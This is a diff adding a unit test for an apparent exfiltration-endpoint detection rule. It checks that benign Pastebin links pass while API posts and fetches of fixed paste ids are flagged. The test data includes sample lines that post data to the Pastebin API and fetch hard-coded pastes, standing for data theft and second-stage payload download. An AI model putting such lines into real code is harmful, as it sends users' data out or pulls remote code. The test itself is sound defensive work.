@@ -260,3 +260,13 @@ it("M1-EXFIL-ENDPOINT ignores CGNAT/Tailscale IPs and example. placeholders", ()
   expect(hits(exfilEndpoint, "a.ts", 'u = "http://100.82.5.118"; v = "https://example.ngrok-free.app"')).toEqual([]);
   expect(hits(exfilEndpoint, "a.ts", 'u = "https://abc123.ngrok-free.app"')).toHaveLength(1);
 });
+
+it("M1-EXFIL-ENDPOINT flags the Pastebin API and hard-coded pastes, not the bare domain (DIGI-NETRA, 6 Dec)", () => {
+  // An OSINT tool that rewrites search-result links to read public pastes sends nothing anywhere.
+  expect(hits(exfilEndpoint, "paste.py", "raw = link.replace('https://pastebin.com/', 'https://pastebin.com/raw/')")).toEqual([]);
+  expect(hits(exfilEndpoint, "a.py", 'u = "https://pastebin.com/settings"')).toEqual([]);
+  // Posting a paste is how stolen data leaves; a fixed paste id is how a second-stage payload arrives.
+  expect(hits(exfilEndpoint, "a.py", 'requests.post("https://pastebin.com/api/api_post.php", data=d)')).toHaveLength(1);
+  expect(hits(exfilEndpoint, "a.js", 'fetch("https://pastebin.com/raw/Xy12AbCd")')).toHaveLength(1);
+  expect(hits(exfilEndpoint, "a.js", 'fetch("https://pastebin.com/0dA3Ux9J")')).toHaveLength(1);
+});
